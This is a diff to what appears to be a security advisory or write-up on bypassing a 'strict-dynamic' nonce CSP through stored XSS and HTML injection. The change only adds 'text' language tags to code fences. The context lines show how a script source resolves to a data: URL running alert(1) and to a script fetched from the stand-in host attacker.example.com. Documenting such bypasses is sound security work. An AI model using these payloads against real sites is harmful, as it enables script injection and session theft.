@@ -20,7 +20,7 @@ stored XSS when chained with persistent HTML injection.
 
 - CSP `script-src` has `strict-dynamic` with `nonce-`:
 
-  ```
+  ```text
   Content-Security-Policy: script-src 'nonce-abc123' 'strict-dynamic'
   ```
 
@@ -94,7 +94,7 @@ accessible via `collection.name`:
 
 Resolves:
 
-```
+```text
 script.src = "data:,alert(1)//" + "/utils.js" = "data:,alert(1)///utils.js"
 ```
 
@@ -108,7 +108,7 @@ script.src = "data:,alert(1)//" + "/utils.js" = "data:,alert(1)///utils.js"
 
 Resolves:
 
-```
+```text
 script.src = "//attacker.example.com/xss/xss.js?" + "/utils.js"
            = "//attacker.example.com/xss/xss.js?/utils.js"
 ```
